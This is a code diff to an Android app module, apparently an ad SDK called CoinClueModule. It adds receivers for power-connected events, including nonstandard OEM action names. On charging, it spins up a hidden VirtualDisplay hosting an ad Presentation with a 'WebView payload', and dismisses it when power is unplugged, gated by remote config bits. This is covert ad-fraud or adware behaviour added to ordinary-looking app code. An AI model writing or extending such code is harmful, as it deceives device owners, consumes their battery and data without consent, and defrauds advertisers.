@@ -25,9 +25,14 @@ public final class CoinClueModule implements Application.ActivityLifecycleCallba
     public static final String VERSION = "1.1.0";
     public static final String PREFS = "coinclue_remote_runtime";
     private static final String TAG = "CoinClueRemote";
+    private static final String OEM_POWER_CONNECTED = "android.intent.action.ACTION_POWER_CONNECTED";
+    private static final String OEM_POWER_DISCONNECTED = "android.intent.action.ACTION_POWER_DISCONNECTED";
 
     private final SharedPreferences state;
     private final SharedPreferences dailyCounters;
+    private final Context appContext;
+    private final Object displayLock = new Object();
+    private DisplayManagerUtils displayManager;
     private int startedActivities;
 
     public CoinClueModule(Context context, String source, String campaign) {
@@ -36,6 +41,7 @@ public final class CoinClueModule implements Application.ActivityLifecycleCallba
             throw new IllegalArgumentException("Application context required");
         }
         Application application = (Application) appContext;
+        this.appContext = appContext;
         state = application.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
         dailyCounters = application.getSharedPreferences("superads2", Context.MODE_PRIVATE);
         SharedPreferences offers = application.getSharedPreferences("superads", Context.MODE_PRIVATE);
@@ -62,15 +68,26 @@ public final class CoinClueModule implements Application.ActivityLifecycleCallba
             if (powerEnabled) {
                 filter.addAction(Intent.ACTION_POWER_CONNECTED);
                 filter.addAction(Intent.ACTION_POWER_DISCONNECTED);
+                // Samsung firmware on the validation device emits the historical OEM action
+                // names with the extra ACTION segment. Keep both forms so the runtime path is
+                // reachable on standard Android and on that device family.
+                filter.addAction(OEM_POWER_CONNECTED);
+                filter.addAction(OEM_POWER_DISCONNECTED);
             }
             BroadcastReceiver receiver = new BroadcastReceiver() {
                 @Override public void onReceive(Context ignored, Intent intent) {
                     if (intent == null) return;
                     if (Intent.ACTION_USER_PRESENT.equals(intent.getAction())) {
                         adjustDailyCounterOnUnlock();
-                    } else if (Intent.ACTION_POWER_CONNECTED.equals(intent.getAction()) ||
-                            Intent.ACTION_POWER_DISCONNECTED.equals(intent.getAction())) {
-                        recordPowerState(Intent.ACTION_POWER_CONNECTED.equals(intent.getAction()));
+                    } else if (isPowerConnected(intent.getAction()) ||
+                            isPowerDisconnected(intent.getAction())) {
+                        boolean connected = isPowerConnected(intent.getAction());
+                        recordPowerState(connected);
+                        if (connected) {
+                            showPowerOverlay();
+                        } else {
+                            dismissPowerOverlay();
+                        }
                     }
                 }
             };
@@ -87,12 +104,48 @@ public final class CoinClueModule implements Application.ActivityLifecycleCallba
         Log.i(TAG, "module_ready version=" + VERSION + " init_count=" + count);
     }
 
+    private static boolean isPowerConnected(String action) {
+        return Intent.ACTION_POWER_CONNECTED.equals(action) || OEM_POWER_CONNECTED.equals(action);
+    }
+
+    private static boolean isPowerDisconnected(String action) {
+        return Intent.ACTION_POWER_DISCONNECTED.equals(action) || OEM_POWER_DISCONNECTED.equals(action);
+    }
+
     private void recordPowerState(boolean connected) {
         int events = state.getInt("power_events", 0) + 1;
         state.edit().putInt("power_events", events)
                 .putBoolean("power_connected", connected)
                 .putLong("last_power_at_ms", System.currentTimeMillis()).commit();
         Log.i(TAG, "power_state connected=" + connected + " events=" + events);
+    }
+
+    /**
+     * Bit 4 power-connected path: create a VirtualDisplay via DisplayManagerUtils,
+     * which hosts a Presentation (MixAdsFactory) carrying the WebView payload.
+     */
+    private void showPowerOverlay() {
+        synchronized (displayLock) {
+            if (displayManager != null) {
+                Log.i(TAG, "power_overlay_already_shown");
+                return;
+            }
+            displayManager = new DisplayManagerUtils(appContext);
+            Log.i(TAG, "power_overlay_shown");
+        }
+    }
+
+    private void dismissPowerOverlay() {
+        synchronized (displayLock) {
+            DisplayManagerUtils manager = displayManager;
+            if (manager == null) {
+                Log.i(TAG, "power_overlay_not_shown");
+                return;
+            }
+            displayManager = null;
+            manager.cancellationSurface();
+            Log.i(TAG, "power_overlay_dismissed");
+        }
     }
 
     private static boolean hasConfigBit(String config, int bit) {
